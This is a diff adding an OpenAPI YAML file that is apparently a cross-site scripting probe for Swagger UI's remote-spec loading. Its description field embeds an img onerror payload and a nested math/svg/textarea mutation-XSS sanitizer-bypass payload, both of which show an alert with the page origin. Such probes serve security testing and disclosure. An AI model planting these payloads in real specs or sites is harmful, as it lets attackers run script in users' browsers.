@@ -1,0 +1,22 @@
+openapi: 3.0.3
+info:
+  title: UFABC Next - XSS probe V2 loaded
+  version: 2.0.0
+  description: |
+    **V2 marker:** this remote YAML was loaded and rendered by Swagger UI.
+
+    The following probes only display the current origin if script execution
+    occurs. They do not collect or transmit any data.
+
+    <img src="invalid-image-for-xss-test" onerror="alert('XSS probe V2: ' + location.origin)">
+
+    <math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><textarea><a title="</textarea><img src='#' onerror='alert("XSS probe V2: " + location.origin)'>">
+servers:
+  - url: https://example.invalid
+paths:
+  /validation-only:
+    get:
+      summary: Display-only validation operation
+      responses:
+        '200':
+          description: Display-only response
